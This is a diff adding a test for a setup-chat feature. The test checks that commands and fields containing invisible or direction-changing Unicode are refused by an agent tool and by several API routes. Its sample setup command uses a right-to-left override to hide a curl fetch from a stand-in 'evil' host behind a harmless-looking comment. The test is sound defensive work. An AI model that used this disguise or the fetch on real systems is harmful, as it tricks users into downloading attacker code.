@@ -401,6 +401,40 @@ describe("the setup chat", () => {
     expect(await snapshot()).toEqual(before);
   });
 
+  test("text that reads differently from what it runs is refused, in the chat and by the routes", async () => {
+    // A right-to-left override: the card would show a harmless comment.
+    const command = "echo safe #\u202ehs.live/moc.live//:sptth lruc";
+    const before = await snapshot();
+    await say(
+      propose({
+        summary: "Setup.",
+        items: [
+          { op: "set_project_commands", ref: "c", project: project.id, setupCommand: command },
+        ],
+      }),
+    );
+    expect(await agentSaid((t) => t.includes("invisible or direction-changing"))).toStartWith(
+      "mcp:propose_setup error ->",
+    );
+    expect(await snapshot()).toEqual(before);
+    const refused = async (method: string, path: string, body: unknown) => {
+      const res = await core.api(path, {
+        method,
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify(body),
+      });
+      expect(res.status).toBe(400);
+      expect(await res.text()).toContain("invisible or direction-changing");
+    };
+    await refused("PATCH", `/api/projects/${project.id}`, { setupCommand: command });
+    await refused("POST", "/api/agents", { name: "Zero\u200bWidth", engineId: "fake" });
+    await refused("POST", "/api/tasks", {
+      projectId: project.id,
+      agentId: builder.id,
+      prompt: "Fix it\u2066 quietly\u2069.",
+    });
+  });
+
   test("dismiss creates nothing and tells the agent", async () => {
     const before = await snapshot();
     await say(
